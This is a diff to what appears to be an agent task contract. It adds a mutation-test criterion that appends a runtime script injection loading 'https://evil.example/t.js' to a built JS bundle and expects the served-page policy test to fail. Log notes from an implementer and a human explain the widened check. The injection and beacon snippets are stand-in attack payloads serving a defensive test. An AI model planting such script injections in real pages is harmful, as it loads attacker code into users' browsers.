@@ -28,6 +28,10 @@
       "verify": "b=$(mktemp) && cp web/dist/assets/*.js \"$b\" && j=$(ls web/dist/assets/*.js) && python3 -c \"import sys;p=sys.argv[1];s=open(p).read();m=s+'\\nfetch(\\\"https://telemetry.example/beacon\\\");';assert m!=s,'mutation did not apply';open(p,'w').write(m)\" \"$j\" && { docker compose run --rm dev cargo test -p eternia-server --test assets the_served_page_violates_nothing_in_its_own_policy -- --exact >/dev/null 2>&1; rc=$?; cp \"$b\" \"$j\"; test $rc -ne 0; }"
     },
     {
+      "check": "A script injected at runtime, pointing at a remote origin, fails the policy check",
+      "verify": "b=$(mktemp) && cp web/dist/assets/*.js \"$b\" && j=$(ls web/dist/assets/*.js) && python3 -c \"import sys;p=sys.argv[1];s=open(p).read();m=s+'\\nvar s=document.createElement(\\\"script\\\");s.src=\\\"https://evil.example/t.js\\\";document.head.appendChild(s);';assert m!=s,'mutation did not apply';open(p,'w').write(m)\" \"$j\" && { docker compose run --rm dev cargo test -p eternia-server --test assets the_served_page_violates_nothing_in_its_own_policy -- --exact >/dev/null 2>&1; rc=$?; cp \"$b\" \"$j\"; test $rc -ne 0; }"
+    },
+    {
       "check": "The unmutated page still passes, so the widened check is not simply red",
       "verify": "docker compose run --rm dev cargo test -p eternia-server --test assets the_served_page_violates_nothing_in_its_own_policy -- --exact 2>&1 | grep -q 'test result: ok. 1 passed'"
     },
@@ -82,6 +86,12 @@
       "agent": "implementer",
       "action": "submitted",
       "note": "Widened the served-page check to fetch every /assets/ route the page references and apply language-appropriate checks to each: data: URIs in full data:<type>/<subtype> form, @import in CSS, eval( and new Function( in JS, and every scheme://host in any body. Two origins the Vue runtime carries as identifiers rather than fetch targets (http://www.w3.org XML namespaces, https://vuejs.org error-documentation link) are allowlisted by whole host, not prefix. All three gaps the T-027 verifier proved now fail, plus the injected-script and @import shapes. make check green."
+    },
+    {
+      "ts": "2026-10-24T21:15:33Z",
+      "agent": "human",
+      "action": "annotated",
+      "note": "Criterion added by the owner's orchestrator after the implementer showed the contract did not pin the attack its own why calls 'the one that matters'. Criterion 3 mutates a fetch(), which is a connect-src violation; an implementation that only grepped for fetch(\"http would satisfy it while leaving a runtime-injected script.src undetected. The delivered code catches both because it extracts bare origins, and the implementer verified the injected-script shape itself -- but evidence an implementer volunteers is not a contract. Now it is."
     }
   ]
 }
